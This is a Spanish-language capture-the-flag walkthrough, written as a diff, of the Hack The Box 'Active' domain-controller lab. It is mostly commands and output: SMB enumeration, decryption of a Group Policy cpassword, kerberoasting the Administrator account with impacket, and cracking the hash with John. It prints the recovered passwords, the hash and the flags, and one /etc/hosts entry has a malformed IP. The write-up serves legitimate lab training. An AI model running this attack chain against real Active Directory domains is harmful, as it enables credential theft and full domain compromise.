@@ -1,0 +1,158 @@
+IP > 10.129.105.146
+
+1️⃣ Enumerar los servicios con NMAP
+
+    sudo nmap -sVC 10.129.105.146 -Pn
+
+        PORT      STATE SERVICE       VERSION
+        53/tcp    open  domain        Microsoft DNS 6.1.7601 (1DB15D39) (Windows Server 2008 R2 SP1)
+        | dns-nsid: 
+        |_  bind.version: Microsoft DNS 6.1.7601 (1DB15D39)
+        88/tcp    open  kerberos-sec  Microsoft Windows Kerberos (server time: 2026-11-25 18:18:53Z)
+        135/tcp   open  msrpc         Microsoft Windows RPC
+        139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+        389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: active.htb, Site: Default-First-Site-Name)
+        445/tcp   open  microsoft-ds?
+        464/tcp   open  kpasswd5?
+        593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+        636/tcp   open  tcpwrapped
+        3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: active.htb, Site: Default-First-Site-Name)
+        3269/tcp  open  tcpwrapped
+        49152/tcp open  msrpc         Microsoft Windows RPC
+        49153/tcp open  msrpc         Microsoft Windows RPC
+        49154/tcp open  msrpc         Microsoft Windows RPC
+        49155/tcp open  msrpc         Microsoft Windows RPC
+        49157/tcp open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+        49158/tcp open  msrpc         Microsoft Windows RPC
+        Service Info: Host: DC; OS: Windows; CPE: cpe:/o:microsoft:windows_server_2008:r2:sp1, cpe:/o:microsoft:windows
+
+        Host script results:
+        | smb2-time: 
+        |   date: 2026-11-25T18:19:51
+        |_  start_date: 2026-11-25T18:15:44
+        | smb2-security-mode: 
+        |   2.1: 
+        |_    Message signing enabled and required
+
+2️⃣ Añadir a /etc/hosts el dominio
+
+    10.10.129.105.146  active.htb
+
+3️⃣ Listar los recursos mediante acceso anónimo 
+
+    smbclient -L //10.129.105.146
+
+        ADMIN$          Disk      Remote Admin
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+        NETLOGON        Disk      Logon server share 
+        Replication     Disk      
+        SYSVOL          Disk      Logon server share 
+        Users           Disk
+
+4️⃣ Usamos smbmap para listarlos pero viendo a cuales de los recursos tenemos acceso 
+
+    smbmap -H 10.129.105.146
+
+        Disk                                                    Permissions     Comment
+        ----                                                    -----------     -------
+        ADMIN$                                                  NO ACCESS       Remote Admin
+        C$                                                      NO ACCESS       Default share
+        IPC$                                                    NO ACCESS       Remote IPC
+        NETLOGON                                                NO ACCESS       Logon server share 
+        Replication                                             READ ONLY
+        SYSVOL                                                  NO ACCESS       Logon server share 
+        Users 
+
+5️⃣ Accedemos al recurso Replication
+
+    smbclient //10.129.105.146/Replication
+
+        smb: \> RECURSE ON: Hace que cuando uses comandos como ls o mget, el cliente entre automáticamente en las subcarpetas en lugar de mostrarte solo el contenido del directorio actual.
+        smb: \> PROMPT OFF: Desactiva la confirmación interactiva.
+        smb: \> mget *
+
+6️⃣ Revisar los ficheros descargados
+
+    En la ruta /home/kali/Escritorio/Maquinas_HTB/Easy/Active_Windows/active.htb/Policies/{31B2F340-016D-11D2-945F-00C04FB984F9}/MACHINE/Preferences/Groups revisamos el fichero: 
+
+        <?xml version="1.0" encoding="utf-8"?>
+        <Groups clsid="{3125E937-EB16-4b4c-9934-544FC6D24D26}">
+            <User clsid="{DF5F1855-51E5-4d24-8B1A-D9BDE98BA1D1}" name="active.htb\SVC_TGS" image="2" changed="2018-07-18 20:46:06" uid="{EF57DA28-5F69-4530-A59E-AAB58578219D}">
+                <Properties action="U" newName="" fullName="" description="" cpassword="edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh+ZGMeXOsQbCpZ3xUjTLfCuNH8pG5aSVYdYw/NglVmQ" changeLogon="0" noChange="1" neverExpires="1" acctDisabled="0" userName="active.htb\SVC_TGS"/>
+            </User>
+        </Groups>
+
+    Se puede ver las credenciales en base 64 y luego en AES-256-CBC. 
+
+    Para desencriptarlo se introduce el siguiente comando: 
+
+        gpp-decrypt 'edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh+ZGMeXOsQbCpZ3xUjTLfCuNH8pG5aSVYdYw/NglVmQ'
+
+    Y nos devuelve la siguiente contraseña: 
+
+        GPPstillStandingStrong2k18
+
+7️⃣ Probar con crackmapexec si la contraseña pertenece al usuario que encontramos en el xml
+
+    crackmapexec smb 10.129.105.146 -u SVC_TGS -p 'GPPstillStandingStrong2k18'
+
+        SMB         10.129.105.146  445    DC               [+] active.htb\SVC_TGS:GPPstillStandingStrong2k18
+
+8️⃣ Conectarnos con las credenciales 
+
+        smbmap -H 10.129.105.146 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18'
+
+    Con esto ya podemos ver otros recursos que podemos leer: 
+
+        Disk                                                    Permissions     Comment
+        ----                                                    -----------     -------
+        ADMIN$                                                  NO ACCESS       Remote Admin
+        C$                                                      NO ACCESS       Default share
+        IPC$                                                    NO ACCESS       Remote IPC
+        NETLOGON                                                READ ONLY       Logon server share 
+        Replication                                             READ ONLY
+        SYSVOL                                                  READ ONLY       Logon server share 
+        Users                                                   READ ONLY
+
+9️⃣ Accedemos a los recursos que podamos
+
+    smbclient -U 'SVC_TGS' //10.129.105.146/Users
+
+1️⃣0️⃣ Obtenemos la user.txt flag
+
+    8bdeb273f29208b0b7545cd7a31928b0
+
+1️⃣1️⃣ Buscar que cuenta tiene un SPN configurado
+
+        ldapsearch -x -H ldap://10.129.105.146 -D "SVC_TGS@active.htb" -w 'GPPstillStandingStrong2k18' -b "dc=active,dc=htb" "(servicePrincipalName=*)" sAMAccountName servicePrincipalName
+
+    Tiene la cuenta de ADMINISTRADOR, por lo que lo hace directamente kerberoasteable.
+
+1️⃣2️⃣ Pedir el TGS directamente con el siguiente comando
+
+    /usr/share/doc/python3-impacket/examples/GetUserSPNs.py active.htb/SVC_TGS:'GPPstillStandingStrong2k18' -dc-ip 10.129.105.146 -request-user Administrator
+
+    Y nos devuelve el siguiente hash
+    
+        $krb5tgs$23$*Administrator$ACTIVE.HTB$active.htb/Administrator*$c7d63f94c7fd8c3020c0c40ff5831b41$bbc57d2a058b67203f9a5f45c9e2a3d0b43885b89d7ffe9beeb3c7bf668f691f6c771912d128d94c9158a2d8e40510a7fbfb3b953253edf8e54513ace3de95e822d63e2ca33738914c60912148b7258dc1c4ecf30d8ade3353e46beba625026ee573bebe0d25dbbd460d490d6ee81be785872a347125e47b84b3de8f31f728de5d82a5a40960c20f4754f3b344a8ca7296468ad5a13d46f97c2afbf67ce72b039cf86b0a55f28a4c097e45463a26061d223b8c55de0b8781d284aaf42d810fffb077f46829ab12d53ed013f930a55e2590e58ef85e020927489876eb659203ae219f8246d803bfef0596d6c3da4404956fe5effab05a4004225d2165bfbd0094a5682fc88f3e13716f4bd345ebba617ab1975b31ffc4440b58259c9a9f1e61e9a396caa2ee8fb922a07d15891744442b38d3970af944bfd9bc4db4320f2530eb897611969d8430542f212a9c94a049e98637b389d9231bddedb18fbbcedd9e17025fdf1fb3539086936b6e73161269da93316b094f0b93c26a30b28f5e70fc45a7f31d219e72b91aea9fc7c93f1776d6ca3ba2aba79bf38af99505ecc90fb9d9d6e1601b2f076fca02327431a501f138f19d0ae43d7b58977c3500acb891fc8cdf5bd9d865467126aafd3ec289fa7f13f31f664ebe1ddfe68ae5978fc2874b8f83f9ff5eee10a11598c9ac6fe92b31962eac3ed95ebbba3310f30a87214e03462ae30e460da742cb4382030b25546ca41966bde236f6130387fa2198962349c323c169100e0ac78af24de0cd66ec32b8b1506ebf222ba80b702cf72361a9b6304024360d733aa80843c9542a7edbf959686b462cb8c54f9e33a5634aab9457b34b2430785b8dbc3e4c5d0c5388ebdbd18e060862754f56c67788ed7e9d065863efea6ae4daff7085cb2afb6947187f92e0e2b5357121c452649a6dc97f46ccde33199a9265a11df14c89f5fdd5e9e922ee9d852fd45b71d05a8e0fcc03af53fd718a185a321efff279ea23fcf3b4cb0dd115b7d531c7f8f099ea500a3fdc82e3613978b7ec4a3e56a5afa3e589c5cc92b83b8a47e23c91e1c51a4e9d6fdc47dacd864c99a1ef01ba2d9f5dd08d20a76f27d4737f94a81ab5385521df7790e3552c0c894ef8d024842c3d048dd036d1ccedef9e76e7af2c62b383bd9aebbf84afa6caeec19572513ba24f14c5f640f0f920d3c4c955ed1f2fab213c59f796392408415ba1b3d0eda6f5fa5c4d93572504a76e2d257edc741251e2
+
+1️⃣3️⃣ Guardar el hash en un fichero 
+
+    echo '$krb5tgs$23$*Administrator$ACTIVE.HTB$active.htb/Administrator*$c7d63f94c7fd8c3020c0c40ff5831b41$bbc57d2a058b67203f9a5f45c9e2a3d0b43885b89d7ffe9beeb3c7bf668f691f6c771912d128d94c9158a2d8e40510a7fbfb3b953253edf8e54513ace3de95e822d63e2ca33738914c60912148b7258dc1c4ecf30d8ade3353e46beba625026ee573bebe0d25dbbd460d490d6ee81be785872a347125e47b84b3de8f31f728de5d82a5a40960c20f4754f3b344a8ca7296468ad5a13d46f97c2afbf67ce72b039cf86b0a55f28a4c097e45463a26061d223b8c55de0b8781d284aaf42d810fffb077f46829ab12d53ed013f930a55e2590e58ef85e020927489876eb659203ae219f8246d803bfef0596d6c3da4404956fe5effab05a4004225d2165bfbd0094a5682fc88f3e13716f4bd345ebba617ab1975b31ffc4440b58259c9a9f1e61e9a396caa2ee8fb922a07d15891744442b38d3970af944bfd9bc4db4320f2530eb897611969d8430542f212a9c94a049e98637b389d9231bddedb18fbbcedd9e17025fdf1fb3539086936b6e73161269da93316b094f0b93c26a30b28f5e70fc45a7f31d219e72b91aea9fc7c93f1776d6ca3ba2aba79bf38af99505ecc90fb9d9d6e1601b2f076fca02327431a501f138f19d0ae43d7b58977c3500acb891fc8cdf5bd9d865467126aafd3ec289fa7f13f31f664ebe1ddfe68ae5978fc2874b8f83f9ff5eee10a11598c9ac6fe92b31962eac3ed95ebbba3310f30a87214e03462ae30e460da742cb4382030b25546ca41966bde236f6130387fa2198962349c323c169100e0ac78af24de0cd66ec32b8b1506ebf222ba80b702cf72361a9b6304024360d733aa80843c9542a7edbf959686b462cb8c54f9e33a5634aab9457b34b2430785b8dbc3e4c5d0c5388ebdbd18e060862754f56c67788ed7e9d065863efea6ae4daff7085cb2afb6947187f92e0e2b5357121c452649a6dc97f46ccde33199a9265a11df14c89f5fdd5e9e922ee9d852fd45b71d05a8e0fcc03af53fd718a185a321efff279ea23fcf3b4cb0dd115b7d531c7f8f099ea500a3fdc82e3613978b7ec4a3e56a5afa3e589c5cc92b83b8a47e23c91e1c51a4e9d6fdc47dacd864c99a1ef01ba2d9f5dd08d20a76f27d4737f94a81ab5385521df7790e3552c0c894ef8d024842c3d048dd036d1ccedef9e76e7af2c62b383bd9aebbf84afa6caeec19572513ba24f14c5f640f0f920d3c4c955ed1f2fab213c59f796392408415ba1b3d0eda6f5fa5c4d93572504a76e2d257edc741251e2' > hash.txt
+
+1️⃣4️⃣ Crackeamos la contraseña con John th Ripper
+
+        john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+ 
+    Y conseguimos la contraseña de Administrator
+
+        Ticketmaster1968
+
+1️⃣5️⃣ Conectarnos con el usuario Administrator
+
+    smbclient -U 'Administrator' //10.129.105.146/Users
+
+1️⃣6️⃣ Obtenemos la root.txt 
+
+    ae54e1006901e08a74521946bae8c716
